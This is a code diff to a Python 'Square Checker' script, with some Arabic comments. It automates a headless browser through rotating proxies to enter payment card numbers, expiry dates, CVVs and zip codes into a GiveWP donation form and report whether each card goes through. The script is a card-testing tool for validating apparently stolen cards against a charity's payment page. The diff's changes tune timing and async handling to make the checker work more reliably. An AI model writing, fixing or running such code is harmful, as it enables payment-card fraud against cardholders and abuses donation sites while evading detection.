@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  test_square.py — Square Checker (stable + proxies)
+#  test_square.py — Square Checker (working version)
 # ============================================================
 
 import asyncio
@@ -54,7 +54,6 @@ def get_next_proxy():
 def mark_proxy_dead(proxy_str):
     if proxy_str:
         _dead_proxies.add(proxy_str)
-        print(f"[!] Marked proxy as dead: {proxy_str.split(':')[0]}", flush=True)
 
 
 class GiveWPSquareChecker:
@@ -157,13 +156,11 @@ class GiveWPSquareChecker:
                 await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
                 await ctx.clear_cookies()
-                # انتظر تحميل الصفحة كاملة (استخدم 60 ثانية للـ goto)
-                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=60_000)
-                await page.wait_for_timeout(3000)
-                await page.reload(wait_until="domcontentloaded", timeout=60_000)
-                await page.wait_for_timeout(3000)
+                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=self.timeout * 1000)
+                await page.wait_for_timeout(5000)
+                await page.reload(wait_until="domcontentloaded", timeout=self.timeout * 1000)
+                await page.wait_for_timeout(5000)
 
-                # انتظار ظهور iframe
                 give_frame = None
                 for _ in range(30):
                     for f in page.frames:
@@ -179,7 +176,6 @@ class GiveWPSquareChecker:
                 if not give_frame:
                     return {"ok": False, "status": "ERROR", "message": "GiveWP iframe not found"}
 
-                # One Time + amount
                 one_time_clicked = False
                 for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
                             'div[role="radio"]:has-text("One Time")', 'span:has-text("One Time")',
@@ -222,8 +218,8 @@ class GiveWPSquareChecker:
                             await btn.click(timeout=10000); break
                     except Exception: continue
 
-                # STEP 2: personal info
-                for i in range(20):
+                # بعد الضغط على الزر، انتظر حتى 18 ثانية (كان 20 ثانية)
+                for i in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -257,8 +253,7 @@ class GiveWPSquareChecker:
                             await btn.click(timeout=10000); break
                     except Exception: continue
 
-                # STEP 3: address
-                for i in range(20):
+                for i in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -298,9 +293,8 @@ class GiveWPSquareChecker:
                 except Exception: pass
                 await give_frame.wait_for_timeout(3000)
 
-                # STEP 4: card iframe
                 card_frame = None
-                for _ in range(40):
+                for _ in range(30):
                     for f in give_frame.child_frames:
                         if "single-card-" in (f.name or "") or "single-card-element" in (f.url or ""):
                             card_frame = f; break
@@ -314,14 +308,14 @@ class GiveWPSquareChecker:
                         try:
                             loc = card_frame.locator(sel).first
                             if await loc.count() > 0:
-                                await loc.click(); await card_frame.wait_for_timeout(200)
+                                await loc.click(); await card_frame.wait_for_timeout(300)
                                 await page.keyboard.press("Control+A")
                                 await page.keyboard.press("Delete")
-                                await card_frame.wait_for_timeout(150)
-                                await page.keyboard.type(value, delay=50)
                                 await card_frame.wait_for_timeout(200)
+                                await page.keyboard.type(value, delay=100)
+                                await card_frame.wait_for_timeout(300)
                                 await page.keyboard.press("Tab")
-                                await card_frame.wait_for_timeout(500)
+                                await card_frame.wait_for_timeout(800)
                                 return True
                         except Exception: continue
                     return False
@@ -337,9 +331,9 @@ class GiveWPSquareChecker:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0 and await loc.is_visible():
-                            await loc.click(); await card_frame.wait_for_timeout(200)
-                            await page.keyboard.type(zip_code, delay=50)
-                            await card_frame.wait_for_timeout(200)
+                            await loc.click(); await card_frame.wait_for_timeout(300)
+                            await page.keyboard.type(zip_code, delay=100)
+                            await card_frame.wait_for_timeout(300)
                             await page.keyboard.press("Tab"); break
                     except Exception: continue
 
@@ -358,7 +352,6 @@ class GiveWPSquareChecker:
                     except Exception: pass
                 await give_frame.wait_for_timeout(1000)
 
-                # STEP 5: submit
                 submitted = False
                 for sel in ['button[type="submit"]:has-text("Donate now")',
                             'button[type="submit"]', 'button:has-text("Donate now")']:
@@ -416,7 +409,7 @@ class GiveWPSquareChecker:
             finally:
                 await browser.close()
 
-    async def check_card(self, ccx):
+    def check_card(self, ccx):
         t0 = time.time()
         if not HAS_PLAYWRIGHT:
             return {"ok": False, "status": "ERROR", "message": "playwright not installed",
@@ -427,7 +420,10 @@ class GiveWPSquareChecker:
                     "card": ccx, "elapsed": 0.0}
         cn, em, ey, cv = (p.strip() for p in parts[:4])
         try:
-            result = await self._submit_async(cn, em, ey, cv)
+            loop = asyncio.new_event_loop()
+            asyncio.set_event_loop(loop)
+            result = loop.run_until_complete(self._submit_async(cn, em, ey, cv))
+            loop.close()
         except Exception as e:
             return {"ok": False, "status": "ERROR",
                     "message": f"exception: {str(e)[:150]}", "card": ccx,
@@ -444,7 +440,7 @@ async def check_square_card_with_retry(card_full, retries=3):
         print(f"\n[Attempt {attempt+1}/{retries}] Proxy: {proxy['host'] if proxy else 'none'}", flush=True)
         try:
             gw = GiveWPSquareChecker(SQUARE_URL, headless=True, proxy=proxy)
-            result = await gw.check_card(card_full)
+            result = gw.check_card(card_full)  # ← sync مش async
             last_result = result
             status = result.get("status", "ERROR")
             msg = result.get("message", "")
